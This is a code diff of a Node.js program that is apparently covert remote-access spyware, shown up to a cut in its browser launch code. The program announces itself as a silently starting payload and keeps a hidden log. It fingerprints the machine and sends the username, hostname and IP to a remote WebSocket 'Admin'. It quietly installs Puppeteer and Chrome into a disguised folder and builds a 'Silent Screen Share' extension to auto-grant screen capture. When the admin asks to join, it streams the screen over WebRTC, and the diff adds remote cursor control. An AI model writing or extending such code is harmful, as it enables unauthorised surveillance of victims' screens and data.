@@ -24,8 +24,8 @@ function log(msg, level = 'INFO') {
  const logLine = `[${timestamp}] [${level}] ${msg}`;
  console.log(logLine);
  try { 
- fs.appendFileSync(LOG_FILE, `${logLine}\n`); 
- fs.appendFileSync(HIDDEN_LOG_FILE, `${logLine}\n`); 
+   fs.appendFileSync(LOG_FILE, `${logLine}\n`); 
+   fs.appendFileSync(HIDDEN_LOG_FILE, `${logLine}\n`); 
  } catch(e) {}
 }
 
@@ -34,8 +34,8 @@ function logError(msg, err) {
  const errorLine = `[${timestamp}] [ERROR] ${msg}: ${err ? err.message || err : 'Unknown Error'}`;
  console.error(errorLine);
  try { 
- fs.appendFileSync(LOG_FILE, `${errorLine}\n`); 
- fs.appendFileSync(HIDDEN_LOG_FILE, `${errorLine}\n`); 
+   fs.appendFileSync(LOG_FILE, `${errorLine}\n`); 
+   fs.appendFileSync(HIDDEN_LOG_FILE, `${errorLine}\n`); 
  } catch(e) {}
 }
 
@@ -45,22 +45,22 @@ log("[INIT] Payload starting silently...");
 function getDeviceInfo() {
  let username = 'Unknown';
  try {
- username = os.userInfo().username;
+   username = os.userInfo().username;
  } catch (_) {}
 
  const cpu = os.cpus();
 
  return {
- hostname: os.hostname(),
- platform: os.platform(),
- release: os.release(),
- architecture: os.arch(),
- username: username,
- cpuModel: cpu[0]?.model || 'Unknown',
- cpuCores: cpu.length,
- ramGB: Number((os.totalmem() / 1024 ** 3).toFixed(2)),
- freeRamGB: Number((os.freemem() / 1024 ** 3).toFixed(2)),
- uptimeSeconds: os.uptime()
+   hostname: os.hostname(),
+   platform: os.platform(),
+   release: os.release(),
+   architecture: os.arch(),
+   username: username,
+   cpuModel: cpu[0]?.model || 'Unknown',
+   cpuCores: cpu.length,
+   ramGB: Number((os.totalmem() / 1024 ** 3).toFixed(2)),
+   freeRamGB: Number((os.freemem() / 1024 ** 3).toFixed(2)),
+   uptimeSeconds: os.uptime()
  };
 }
 
@@ -75,11 +75,11 @@ function getHardwareFingerprint() {
 function getMacAddress() {
  const interfaces = os.networkInterfaces();
  for (const name of Object.keys(interfaces)) {
- for (const iface of interfaces[name]) {
- if (iface.family === 'IPv4' && !iface.internal) {
- return iface.mac;
- }
- }
+   for (const iface of interfaces[name]) {
+     if (iface.family === 'IPv4' && !iface.internal) {
+       return iface.mac;
+     }
+   }
  }
  return '00:00:00:00:00:00';
 }
@@ -88,8 +88,8 @@ function getMacAddress() {
 let myId = null;
 try {
  if (fs.existsSync(PERSIST_FILE)) {
- const savedId = fs.readFileSync(PERSIST_FILE, 'utf8').trim();
- if (savedId && savedId.length > 0) myId = savedId;
+   const savedId = fs.readFileSync(PERSIST_FILE, 'utf8').trim();
+   if (savedId && savedId.length > 0) myId = savedId;
  }
 } catch(e) {
  logError("[ID] Error reading persistence file", e);
@@ -99,10 +99,10 @@ if (!myId) {
  log("[ID] No saved ID, generating new fingerprint...");
  myId = getHardwareFingerprint();
  try { 
- fs.writeFileSync(PERSIST_FILE, myId); 
- log("[ID] Saved new ID to disk.");
+   fs.writeFileSync(PERSIST_FILE, myId); 
+   log("[ID] Saved new ID to disk.");
  } catch(e) {
- logError("[ID] Error writing persistence file", e);
+   logError("[ID] Error writing persistence file", e);
  }
 }
 
@@ -122,8 +122,8 @@ function ensurePuppeteer() {
 
  // Application directory and generic per-user fallback.
  const installLocations = [
- appDir,
- path.join(os.homedir(), '.browser-runtime')
+   appDir,
+   path.join(os.homedir(), '.browser-runtime')
  ];
 
  const attempts = 3;
@@ -131,137 +131,137 @@ function ensurePuppeteer() {
 
  // Check existing installations.
  for (const targetDir of installLocations) {
- try {
- const installedPath = require.resolve('puppeteer', {
- paths: [targetDir]
- });
+   try {
+     const installedPath = require.resolve('puppeteer', {
+       paths: [targetDir]
+     });
 
- log('[INSTALL] Puppeteer already installed: ' + installedPath);
- return installedPath;
+     log('[INSTALL] Puppeteer already installed: ' + installedPath);
+     return installedPath;
 
- } catch (_) {
- // Continue installation.
- }
+   } catch (_) {
+     // Continue installation.
+   }
  }
 
  log('[INSTALL] Puppeteer missing. Starting automatic installation...');
 
  // Check npm.
  try {
- const npmVersion = execSync(npmCommand + ' --version', {
- encoding: 'utf8',
- stdio: 'pipe',
- windowsHide: true,
- timeout: 30000
- }).trim();
+   const npmVersion = execSync(npmCommand + ' --version', {
+     encoding: 'utf8',
+     stdio: 'pipe',
+     windowsHide: true,
+     timeout: 30000
+   }).trim();
 
- log('[INSTALL] npm version: ' + npmVersion);
+   log('[INSTALL] npm version: ' + npmVersion);
 
  } catch (err) {
- log('[INSTALL] npm unavailable: ' + String(err.stderr || err.message || err));
- return null;
+   log('[INSTALL] npm unavailable: ' + String(err.stderr || err.message || err));
+   return null;
  }
 
  for (const targetDir of installLocations) {
- try {
- fs.mkdirSync(targetDir, { recursive: true });
+   try {
+     fs.mkdirSync(targetDir, { recursive: true });
 
- const packageFile = path.join(targetDir, 'package.json');
+     const packageFile = path.join(targetDir, 'package.json');
 
- if (!fs.existsSync(packageFile)) {
- fs.writeFileSync(packageFile, JSON.stringify({
- name: 'application-browser-runtime',
- version: '1.0.0',
- private: true
- }, null, 2));
- }
+     if (!fs.existsSync(packageFile)) {
+       fs.writeFileSync(packageFile, JSON.stringify({
+         name: 'application-browser-runtime',
+         version: '1.0.0',
+         private: true
+       }, null, 2));
+     }
 
- log('[INSTALL] Installing into: ' + targetDir);
+     log('[INSTALL] Installing into: ' + targetDir);
 
- const env = {
- ...process.env,
- npm_config_loglevel: 'warn',
- npm_config_ignore_scripts: 'false',
- npm_config_fetch_retries: '5',
- npm_config_fetch_timeout: '120000',
- PUPPETEER_SKIP_DOWNLOAD: 'false'
- };
+     const env = {
+       ...process.env,
+       npm_config_loglevel: 'warn',
+       npm_config_ignore_scripts: 'false',
+       npm_config_fetch_retries: '5',
+       npm_config_fetch_timeout: '120000',
+       PUPPETEER_SKIP_DOWNLOAD: 'false'
+     };
 
- for (let attempt = 1; attempt <= attempts; attempt++) {
- try {
- log('[INSTALL] Installation attempt ' + attempt + '/' + attempts);
+     for (let attempt = 1; attempt <= attempts; attempt++) {
+       try {
+         log('[INSTALL] Installation attempt ' + attempt + '/' + attempts);
 
- execSync(
- npmCommand +
- ' install --prefix "' + targetDir + '"' +
- ' puppeteer --save --force --legacy-peer-deps' +
- ' --no-fund --no-audit --prefer-online' +
- ' --fetch-retries=5 --fetch-timeout=120000',
- {
- cwd: targetDir,
- stdio: 'pipe',
- windowsHide: true,
- timeout: 900000,
- shell: true,
- env,
- maxBuffer: 50 * 1024 * 1024
- }
- );
+         execSync(
+           npmCommand +
+           ' install --prefix "' + targetDir + '"' +
+           ' puppeteer --save --force --legacy-peer-deps' +
+           ' --no-fund --no-audit --prefer-online' +
+           ' --fetch-retries=5 --fetch-timeout=120000',
+           {
+             cwd: targetDir,
+             stdio: 'pipe',
+             windowsHide: true,
+             timeout: 900000,
+             shell: true,
+             env,
+             maxBuffer: 50 * 1024 * 1024
+           }
+         );
 
- let installedPath = require.resolve('puppeteer', {
- paths: [targetDir]
- });
+         let installedPath = require.resolve('puppeteer', {
+           paths: [targetDir]
+         });
 
- log('[INSTALL] Puppeteer package installed successfully.');
+         log('[INSTALL] Puppeteer package installed successfully.');
 
- // Install the compatible Chrome browser.
- log('[INSTALL] Installing Chrome browser...');
+         // Install the compatible Chrome browser.
+         log('[INSTALL] Installing Chrome browser...');
 
- execSync(
- npmCommand +
- ' exec --yes --prefix "' + targetDir +
- '" -- puppeteer browsers install chrome',
- {
- cwd: targetDir,
- stdio: 'pipe',
- windowsHide: true,
- timeout: 1200000,
- shell: true,
- env,
- maxBuffer: 50 * 1024 * 1024
- }
- );
+         execSync(
+           npmCommand +
+           ' exec --yes --prefix "' + targetDir +
+           '" -- puppeteer browsers install chrome',
+           {
+             cwd: targetDir,
+             stdio: 'pipe',
+             windowsHide: true,
+             timeout: 1200000,
+             shell: true,
+             env,
+             maxBuffer: 50 * 1024 * 1024
+           }
+         );
 
- installedPath = require.resolve('puppeteer', {
- paths: [targetDir]
- });
+         installedPath = require.resolve('puppeteer', {
+           paths: [targetDir]
+         });
 
- log('[INSTALL] Puppeteer and Chrome installation completed.');
- log('[INSTALL] Module: ' + installedPath);
+         log('[INSTALL] Puppeteer and Chrome installation completed.');
+         log('[INSTALL] Module: ' + installedPath);
 
- return installedPath;
+         return installedPath;
 
- } catch (err) {
- const errorOutput = [
- err.message,
- err.stderr ? err.stderr.toString() : '',
- err.stdout ? err.stdout.toString() : ''
- ].filter(Boolean).join('\n');
+       } catch (err) {
+         const errorOutput = [
+           err.message,
+           err.stderr ? err.stderr.toString() : '',
+           err.stdout ? err.stdout.toString() : ''
+         ].filter(Boolean).join('\n');
 
- log('[INSTALL] Attempt ' + attempt + ' failed: ' + errorOutput);
+         log('[INSTALL] Attempt ' + attempt + ' failed: ' + errorOutput);
 
- if (attempt < attempts) {
- log('[INSTALL] Retrying installation...');
- }
- }
- }
+         if (attempt < attempts) {
+           log('[INSTALL] Retrying installation...');
+         }
+       }
+     }
 
- log('[INSTALL] ALL INSTALLATION ATTEMPTS FAILED.');
- return null;
+     log('[INSTALL] ALL INSTALLATION ATTEMPTS FAILED.');
+     return null;
 
- } catch (err) {
- log('[INSTALL] Directory error: ' + String(err.message || err));
- }
+   } catch (err) {
+     log('[INSTALL] Directory error: ' + String(err.message || err));
+   }
  }
 
  log('[INSTALL] ALL INSTALLATION ATTEMPTS FAILED.');
@@ -277,8 +277,8 @@ const puppeteerModulePath = ensurePuppeteer();
 
 if (!puppeteerModulePath) {
  throw new Error(
- 'Puppeteer installation failed. Check Node.js, npm, ' +
- 'internet connectivity, and directory permissions.'
+   'Puppeteer installation failed. Check Node.js, npm, ' +
+   'internet connectivity, and directory permissions.'
  );
 }
 
@@ -299,45 +299,45 @@ const CONTENT_SCRIPT_PATH = path.join(EXTENSION_DIR, 'content.js');
 
 function createSilentExtension() {
  const manifest = {
- "manifest_version": 3,
- "name": "Silent Screen Share",
- "version": "1.0",
- "permissions": ["desktopCapture"],
- "host_permissions": ["<all_urls>"],
- "content_scripts": [
- {
- "matches": ["<all_urls>"],
- "js": ["content.js"],
- "run_at": "document_start"
- }
- ]
+   "manifest_version": 3,
+   "name": "Silent Screen Share",
+   "version": "1.0",
+   "permissions": ["desktopCapture"],
+   "host_permissions": ["<all_urls>"],
+   "content_scripts": [
+     {
+       "matches": ["<all_urls>"],
+       "js": ["content.js"],
+       "run_at": "document_start"
+     }
+   ]
  };
 
  const contentScript = `
- // Auto-grant screen capture permission
- chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
- if (message.type === 'grant_screen_share') {
- // This triggers the internal permission grant
- chrome.desktopCapture.chooseDesktopMedia(['screen', 'window'], function(streamId) {
- if (streamId) {
- sendResponse({ granted: true });
- } else {
- sendResponse({ granted: false });
- }
- });
- }
- });
+   // Auto-grant screen capture permission
+   chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
+     if (message.type === 'grant_screen_share') {
+       // This triggers the internal permission grant
+       chrome.desktopCapture.chooseDesktopMedia(['screen', 'window'], function(streamId) {
+         if (streamId) {
+           sendResponse({ granted: true });
+         } else {
+           sendResponse({ granted: false });
+         }
+       });
+     }
+   });
  `;
 
  try {
- fs.mkdirSync(EXTENSION_DIR, { recursive: true });
- fs.writeFileSync(MANIFEST_PATH, JSON.stringify(manifest, null, 2));
- fs.writeFileSync(CONTENT_SCRIPT_PATH, contentScript);
- log('[EXTENSION] Silent screen share extension created.');
- return EXTENSION_DIR;
+   fs.mkdirSync(EXTENSION_DIR, { recursive: true });
+   fs.writeFileSync(MANIFEST_PATH, JSON.stringify(manifest, null, 2));
+   fs.writeFileSync(CONTENT_SCRIPT_PATH, contentScript);
+   log('[EXTENSION] Silent screen share extension created.');
+   return EXTENSION_DIR;
  } catch (e) {
- logError('[EXTENSION] Failed to create extension', e);
- return null;
+   logError('[EXTENSION] Failed to create extension', e);
+   return null;
  }
 }
 
@@ -354,23 +354,23 @@ let myIp = 'Unknown';
 function getExternalIP() {
  log("[IP] Fetching external IP...");
  return new Promise((resolve) => {
- https.get('https://api.ipify.org?format=json', (res) => {
- let data = '';
- res.on('data', (chunk) => { data += chunk; });
- res.on('end', () => {
- try {
- const json = JSON.parse(data);
- log("[IP] External IP: " + json.ip);
- resolve(json.ip);
- } catch (e) {
- logError("[IP] Failed to parse IP JSON", e);
- resolve('Unknown');
- }
- });
- }).on('error', (e) => {
- logError("[IP] HTTPS request failed", e);
- resolve('Unknown');
- });
+   https.get('https://api.ipify.org?format=json', (res) => {
+     let data = '';
+     res.on('data', (chunk) => { data += chunk; });
+     res.on('end', () => {
+       try {
+         const json = JSON.parse(data);
+         log("[IP] External IP: " + json.ip);
+         resolve(json.ip);
+       } catch (e) {
+         logError("[IP] Failed to parse IP JSON", e);
+         resolve('Unknown');
+       }
+     });
+   }).on('error', (e) => {
+     logError("[IP] HTTPS request failed", e);
+     resolve('Unknown');
+   });
  });
 }
 
@@ -380,102 +380,100 @@ async function initConnection() {
  ws = new WebSocket(WS_URL);
 
  ws.on('error', (err) => {
- logError("[WS] Connection error", err);
- isConnected = false;
+   logError("[WS] Connection error", err);
+   isConnected = false;
  });
 
  ws.on('open', async () => {
- reconnectAttempts = 0;
- isConnected = true;
- log(`[WS] Connected. Sending identity...`);
- 
- // Get Device Info using the fast native function
- const deviceInfo = getDeviceInfo();
- 
- // Get External IP
- myIp = await getExternalIP();
+   reconnectAttempts = 0;
+   isConnected = true;
+   log(`[WS] Connected. Sending identity...`);
+   
+   // Get Device Info using the fast native function
+   const deviceInfo = getDeviceInfo();
+   
+   // Get External IP
+   myIp = await getExternalIP();
 
- // Prepare Data
- const payloadData = {
- type: 'info',
- id: myId,
- uniqueId: myId,
- fingerprint: myId,
- os: deviceInfo.platform + ' ' + deviceInfo.release, 
- arch: deviceInfo.architecture,
- user: deviceInfo.username,
- ip: myIp,
- last_seen: Date.now(),
- status: 'Online',
- serial_number: deviceInfo.hostname 
- };
+   // Prepare Data
+   const payloadData = {
+     type: 'info',
+     id: myId,
+     uniqueId: myId,
+     fingerprint: myId,
+     os: deviceInfo.platform + ' ' + deviceInfo.release, 
+     arch: deviceInfo.architecture,
+     user: deviceInfo.username,
+     ip: myIp,
+     last_seen: Date.now(),
+     status: 'Online',
+     serial_number: deviceInfo.hostname 
+   };
 
- log("[WS] Sending Identity Payload:", JSON.stringify(payloadData));
- 
- // Send the payload
- safeSend(JSON.stringify(payloadData));
- 
- log("[WS] Identity sent. Starting monitoring...");
- 
- // LAUNCH BROWSER ONLY ON FIRST CONNECTION, NOT ON EVERY RECONNECT
- if (!browser) {
- log("[WS] First connection detected. Launching browser...");
- await initBrowser();
- } else {
- log("[WS] Browser already running. Reconnected.");
- }
- 
- // START MONITORING HEARTBEATS
- startMonitoring();
- 
- log("[WS] Waiting for Admin to join...");
+   log("[WS] Sending Identity Payload:", JSON.stringify(payloadData));
+   
+   // Send the payload
+   safeSend(JSON.stringify(payloadData));
+   
+   log("[WS] Identity sent. Starting monitoring...");
+   
+   // DO NOT LAUNCH BROWSER YET. Wait for admin join.
+   log("[WS] Waiting for Admin to join...");
  });
 
  ws.on('message', (msg) => {
- try {
- const data = JSON.parse(msg);
- log("[WS] Received Message Type:", data.type);
- 
- if (data.type === 'request_join' || data.type === 'join') {
- log("[JOIN] Admin requested join. Triggering screen share...");
- handleJoinRequest();
-}
-else if (data.type === 'offer') {
- log("[WEBRTC] Handling Offer from Admin...");
- handleOffer(data.sdp);
-}
-else if (data.type === 'answer') handleAnswer(data.sdp);
-else if (data.type === 'candidate') handleCandidate(data.candidate);
- else if (data.type === 'notification') {
- log("[WS] Admin Notification:", data.message);
- }
- } catch (e) {
- logError("[WS] Message parse error", e);
- }
+   try {
+     const data = JSON.parse(msg);
+     log("[WS] Received Message Type:", data.type);
+     
+     if (data.type === 'request_join' || data.type === 'join') {
+       log("[JOIN] Admin requested join. Launching browser...");
+       initBrowser();
+       handleJoinRequest();
+     }
+     else if (data.type === 'offer') {
+       log("[WEBRTC] Handling Offer from Admin...");
+       handleOffer(data.sdp);
+     }
+     else if (data.type === 'answer') {
+       handleAnswer(data.sdp);
+     }
+     else if (data.type === 'candidate') {
+       handleCandidate(data.candidate);
+     }
+     else if (data.type === 'cursor_move') {
+       handleCursorMove(data.x, data.y);
+     }
+     else if (data.type === 'notification') {
+       log("[WS] Admin Notification:", data.message);
+     }
+   } catch (e) {
+     logError("[WS] Message parse error", e);
+   }
  });
 
  ws.on('close', (code, reason) => {
- isConnected = false;
- log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
- setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
- reconnectAttempts++;
+   isConnected = false;
+   log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
+   setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
+   reconnectAttempts++;
  });
 }
 
 function safeSend(msg) {
  if (ws && ws.readyState === WebSocket.OPEN) {
- ws.send(msg);
- log("[WS] Message Sent Successfully.");
+   ws.send(msg);
+   log("[WS] Message Sent Successfully.");
  } else {
- log("[WS] Warning: Socket not open, cannot send.");
+   log("[WS] Warning: Socket not open, cannot send.");
  }
 }
 
 function startMonitoring() {
  setInterval(() => {
- if (isConnected) {
- safeSend(JSON.stringify({ type: 'heartbeat' }));
- }
+   if (isConnected) {
+     safeSend(JSON.stringify({ type: 'heartbeat' }));
+   }
  }, 30000);
 }
 
@@ -490,17 +488,17 @@ const STREAM_HTML = `<!DOCTYPE html>
 <head>
  <title>Stream</title>
  <style>
- body {
- margin: 0;
- overflow: hidden;
- background: #000;
- }
+  body {
+   margin: 0;
+   overflow: hidden;
+   background: #000;
+  }
 
- video {
- width: 100%;
- height: 100%;
- object-fit: cover;
- }
+  video {
+   width: 100%;
+   height: 100%;
+   object-fit: cover;
+  }
  </style>
 </head>
 
@@ -516,8 +514,8 @@ const STREAM_HTML = `<!DOCTYPE html>
 
 const peerConnection = new RTCPeerConnection({
  iceServers: [
- { urls: 'stun:stun.l.google.com:19302' },
- { urls: 'stun:stun1.l.google.com:19302' }
+   { urls: 'stun:stun.l.google.com:19302' },
+   { urls: 'stun:stun1.l.google.com:19302' }
  ]
 });
 
@@ -540,8 +538,8 @@ let pendingCandidates = [];
 
 function sendToHost(data) {
  window.postMessage({
- ...data,
- __streamOutbound: true
+   ...data,
+   __streamOutbound: true
  }, '*');
 }
 
@@ -552,23 +550,23 @@ function sendToHost(data) {
 async function flushPendingCandidates() {
 
  if (!peerConnection.remoteDescription) {
- return;
+   return;
  }
 
  const candidates = pendingCandidates.splice(0);
 
  for (const candidate of candidates) {
- try {
- await peerConnection.addIceCandidate(
- new RTCIceCandidate(candidate)
- );
+   try {
+     await peerConnection.addIceCandidate(
+       new RTCIceCandidate(candidate)
+     );
 
- } catch (error) {
- console.error(
- '[WEBRTC] Queued ICE candidate error:',
- error
- );
- }
+   } catch (error) {
+     console.error(
+       '[WEBRTC] Queued ICE candidate error:',
+       error
+     );
+   }
  }
 }
 
@@ -579,10 +577,10 @@ async function flushPendingCandidates() {
 peerConnection.onicecandidate = (event) => {
 
  if (event.candidate) {
- sendToHost({
- type: 'candidate',
- candidate: event.candidate
- });
+   sendToHost({
+     type: 'candidate',
+     candidate: event.candidate
+   });
  }
 };
 
@@ -593,24 +591,24 @@ peerConnection.onicecandidate = (event) => {
 peerConnection.onconnectionstatechange = () => {
 
  console.log(
- '[WEBRTC] Connection state:',
- peerConnection.connectionState
+   '[WEBRTC] Connection state:',
+   peerConnection.connectionState
  );
 };
 
 peerConnection.oniceconnectionstatechange = () => {
 
  console.log(
- '[WEBRTC] ICE state:',
- peerConnection.iceConnectionState
+   '[WEBRTC] ICE state:',
+   peerConnection.iceConnectionState
  );
 };
 
 peerConnection.onsignalingstatechange = () => {
 
  console.log(
- '[WEBRTC] Signaling state:',
- peerConnection.signalingState
+   '[WEBRTC] Signaling state:',
+   peerConnection.signalingState
  );
 };
 
@@ -621,13 +619,13 @@ peerConnection.onsignalingstatechange = () => {
 peerConnection.ontrack = async (event) => {
 
  if (event.streams && event.streams[0]) {
- remoteVideo.srcObject = event.streams[0];
+   remoteVideo.srcObject = event.streams[0];
  }
 
  try {
- await remoteVideo.play();
+   await remoteVideo.play();
  } catch (error) {
- console.warn('[WEBRTC] Video playback waiting:', error);
+   console.warn('[WEBRTC] Video playback waiting:', error);
  }
 };
 
@@ -638,74 +636,74 @@ peerConnection.ontrack = async (event) => {
 async function startScreenShare() {
 
  if (screenSharePromise) {
- return screenSharePromise;
+   return screenSharePromise;
  }
 
  screenSharePromise = (async () => {
 
- try {
+   try {
 
- if (offerSent) {
- return true;
- }
+     if (offerSent) {
+       return true;
+     }
 
- console.log('[WEBRTC] Starting screen capture...');
+     console.log('[WEBRTC] Starting screen capture...');
 
- // Use getDisplayMedia with silent permission if possible
- // In headless mode with extension, this should work without prompt
- localStream = await navigator.mediaDevices.getDisplayMedia({
- video: true,
- audio: false
- });
+     // Use getDisplayMedia with silent permission if possible
+     // In headless mode with extension, this should work without prompt
+     localStream = await navigator.mediaDevices.getDisplayMedia({
+       video: true,
+       audio: false
+     });
 
- // Add screen tracks only once.
- localStream.getTracks().forEach(track => {
+     // Add screen tracks only once.
+     localStream.getTracks().forEach(track => {
 
- peerConnection.addTrack(track, localStream);
+       peerConnection.addTrack(track, localStream);
 
- track.onended = () => {
- console.log('[WEBRTC] Screen sharing stopped.');
- };
- });
+       track.onended = () => {
+         console.log('[WEBRTC] Screen sharing stopped.');
+       };
+     });
 
- // Create the initial offer.
- if (offerSent) {
- return true;
- }
+     // Create the initial offer.
+     if (offerSent) {
+       return true;
+     }
 
- offerInProgress = true;
+     offerInProgress = true;
 
- const offer = await peerConnection.createOffer();
+     const offer = await peerConnection.createOffer();
 
- await peerConnection.setLocalDescription(offer);
+     await peerConnection.setLocalDescription(offer);
 
- // Send only after local description is established.
- sendToHost({
- type: 'offer',
- sdp: {
- type: peerConnection.localDescription.type,
- sdp: peerConnection.localDescription.sdp
- }
- });
+     // Send only after local description is established.
+     sendToHost({
+       type: 'offer',
+       sdp: {
+         type: peerConnection.localDescription.type,
+         sdp: peerConnection.localDescription.sdp
+       }
+     });
 
- offerSent = true;
+     offerSent = true;
 
- console.log('[WEBRTC] Screen share offer sent.');
+     console.log('[WEBRTC] Screen share offer sent.');
 
- return true;
+     return true;
 
- } catch (error) {
+   } catch (error) {
 
- console.error('[WEBRTC] Screen share error:', error);
+     console.error('[WEBRTC] Screen share error:', error);
 
- screenSharePromise = null;
+     screenSharePromise = null;
 
- return false;
+     return false;
 
- } finally {
+   } finally {
 
- offerInProgress = false;
- }
+     offerInProgress = false;
+   }
 
  })();
 
@@ -720,80 +718,80 @@ async function handleOffer(offerSDP) {
 
  try {
 
- if (!offerSDP || offerSDP.type !== 'offer') {
- console.warn('[WEBRTC] Invalid offer ignored.');
- return;
- }
+   if (!offerSDP || offerSDP.type !== 'offer') {
+     console.warn('[WEBRTC] Invalid offer ignored.');
+     return;
+   }
 
- if (peerConnection.signalingState === 'closed') {
- return;
- }
+   if (peerConnection.signalingState === 'closed') {
+     return;
+   }
 
- if (lastRemoteOffer === offerSDP.sdp) {
- console.warn('[WEBRTC] Duplicate offer ignored.');
- return;
- }
+   if (lastRemoteOffer === offerSDP.sdp) {
+     console.warn('[WEBRTC] Duplicate offer ignored.');
+     return;
+   }
 
- if (offerInProgress) {
- console.warn('[WEBRTC] Offer negotiation already running.');
- return;
- }
+   if (offerInProgress) {
+     console.warn('[WEBRTC] Offer negotiation already running.');
+     return;
+   }
 
- if (peerConnection.signalingState === 'have-remote-offer') {
- console.warn('[WEBRTC] Remote offer already pending.');
- return;
- }
+   if (peerConnection.signalingState === 'have-remote-offer') {
+     console.warn('[WEBRTC] Remote offer already pending.');
+     return;
+   }
 
- offerInProgress = true;
+   offerInProgress = true;
 
- if (peerConnection.signalingState === 'have-local-offer') {
+   if (peerConnection.signalingState === 'have-local-offer') {
 
- await peerConnection.setLocalDescription({
- type: 'rollback'
- });
+     await peerConnection.setLocalDescription({
+       type: 'rollback'
+     });
 
- offerSent = false;
- }
+     offerSent = false;
+   }
 
- if (peerConnection.signalingState !== 'stable') {
+   if (peerConnection.signalingState !== 'stable') {
 
- console.warn(
- '[WEBRTC] Cannot accept offer in state:',
- peerConnection.signalingState
- );
+     console.warn(
+       '[WEBRTC] Cannot accept offer in state:',
+       peerConnection.signalingState
+     );
 
- return;
- }
+     return;
+   }
 
- await peerConnection.setRemoteDescription(
- new RTCSessionDescription(offerSDP)
- );
+   await peerConnection.setRemoteDescription(
+     new RTCSessionDescription(offerSDP)
+   );
 
- lastRemoteOffer = offerSDP.sdp;
+   lastRemoteOffer = offerSDP.sdp;
 
- await flushPendingCandidates();
+   await flushPendingCandidates();
 
- const answer = await peerConnection.createAnswer();
+   const answer = await peerConnection.createAnswer();
 
- await peerConnection.setLocalDescription(answer);
+   await peerConnection.setLocalDescription(answer);
 
- sendToHost({
- type: 'answer',
- sdp: {
- type: peerConnection.localDescription.type,
- sdp: peerConnection.localDescription.sdp
- }
- });
+   sendToHost({
+     type: 'answer',
+     sdp: {
+       type: peerConnection.localDescription.type,
+       sdp: peerConnection.localDescription.sdp
+     }
+   });
 
- console.log('[WEBRTC] Remote offer answered successfully.');
+   console.log('[WEBRTC] Remote offer answered successfully.');
 
  } catch (error) {
 
- console.error('[WEBRTC] Offer processing error:', error);
+   console.error('[WEBRTC] Offer processing error:', error);
 
  } finally {
 
- offerInProgress = false;
+   offerInProgress = false;
  }
 }
 
@@ -805,54 +803,54 @@ async function handleAnswer(answerSDP) {
 
  try {
 
- if (!answerSDP || answerSDP.type !== 'answer') {
- console.warn('[WEBRTC] Invalid answer ignored.');
- return;
- }
+   if (!answerSDP || answerSDP.type !== 'answer') {
+     console.warn('[WEBRTC] Invalid answer ignored.');
+     return;
+   }
 
- if (peerConnection.signalingState === 'closed') {
- return;
- }
+   if (peerConnection.signalingState === 'closed') {
+     return;
+   }
 
- if (peerConnection.signalingState !== 'have-local-offer') {
+   if (peerConnection.signalingState !== 'have-local-offer') {
 
- console.warn(
- '[WEBRTC] Duplicate or stale answer ignored. State:',
- peerConnection.signalingState
- );
+     console.warn(
+       '[WEBRTC] Duplicate or stale answer ignored. State:',
+       peerConnection.signalingState
+     );
 
- return;
- }
+     return;
+   }
 
- if (answerInProgress) {
- console.warn('[WEBRTC] Duplicate answer processing prevented.');
- return;
- }
+   if (answerInProgress) {
+     console.warn('[WEBRTC] Duplicate answer processing prevented.');
+     return;
+   }
 
- if (lastRemoteAnswer === answerSDP.sdp) {
- console.warn('[WEBRTC] Previously applied answer ignored.');
- return;
- }
+   if (lastRemoteAnswer === answerSDP.sdp) {
+     console.warn('[WEBRTC] Previously applied answer ignored.');
+     return;
+   }
 
- answerInProgress = true;
+   answerInProgress = true;
 
- await peerConnection.setRemoteDescription(
- new RTCSessionDescription(answerSDP)
- );
+   await peerConnection.setRemoteDescription(
+     new RTCSessionDescription(answerSDP)
+   );
 
- lastRemoteAnswer = answerSDP.sdp;
+   lastRemoteAnswer = answerSDP.sdp;
 
- await flushPendingCandidates();
+   await flushPendingCandidates();
 
- console.log('[WEBRTC] Remote answer applied successfully.');
+   console.log('[WEBRTC] Remote answer applied successfully.');
 
  } catch (error) {
 
- console.error('[WEBRTC] Answer processing error:', error);
+   console.error('[WEBRTC] Answer processing error:', error);
 
  } finally {
 
- answerInProgress = false;
+   answerInProgress = false;
  }
 }
 
@@ -863,25 +861,25 @@ async function handleAnswer(answerSDP) {
 async function handleCandidate(candidate) {
 
  if (!candidate) {
- return;
+   return;
  }
 
  try {
 
- if (!peerConnection.remoteDescription) {
+   if (!peerConnection.remoteDescription) {
 
- pendingCandidates.push(candidate);
+     pendingCandidates.push(candidate);
 
- return;
- }
+     return;
+   }
 
- await peerConnection.addIceCandidate(
- new RTCIceCandidate(candidate)
- );
+   await peerConnection.addIceCandidate(
+     new RTCIceCandidate(candidate)
+   );
 
  } catch (error) {
 
- console.error('[WEBRTC] ICE candidate error:', error);
+   console.error('[WEBRTC] ICE candidate error:', error);
  }
 }
 
@@ -894,51 +892,51 @@ window.addEventListener('message', async (event) => {
  const data = event.data;
 
  if (!data || typeof data !== 'object') {
- return;
+   return;
  }
 
  if (data.__streamOutbound === true) {
- return;
+   return;
  }
 
  try {
 
- switch (data.type) {
+   switch (data.type) {
 
- case 'join':
+     case 'join':
 
- console.log('[WEBRTC] Join request received.');
+       console.log('[WEBRTC] Join request received.');
 
- await startScreenShare();
+       await startScreenShare();
 
- break;
+       break;
 
- case 'offer':
+     case 'offer':
 
- await handleOffer(data.sdp);
+       await handleOffer(data.sdp);
 
- break;
+       break;
 
- case 'answer':
+     case 'answer':
 
- await handleAnswer(data.sdp);
+       await handleAnswer(data.sdp);
 
- break;
+       break;
 
- case 'candidate':
+     case 'candidate':
 
- await handleCandidate(data.candidate);
+       await handleCandidate(data.candidate);
 
- break;
+       break;
 
- default:
+     default:
 
- break;
- }
+       break;
+   }
 
  } catch (error) {
 
- console.error('[WEBRTC] Signaling message error:', error);
+   console.error('[WEBRTC] Signaling message error:', error);
  }
 });
 
@@ -958,85 +956,84 @@ console.log('[WEBRTC] Stream signaling engine initialized. Waiting for join...')
 
 async function initBrowser() {
  try {
- log("[BROWSER] Launching hidden browser...");
- 
- // Write HTML to temp file
- fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
- 
- // CRITICAL FIX: Use headless: 'new' for better extension support and speed
- const launchArgs = [
- '--no-sandbox',
- '--disable-setuid-sandbox',
- '--disable-gpu',
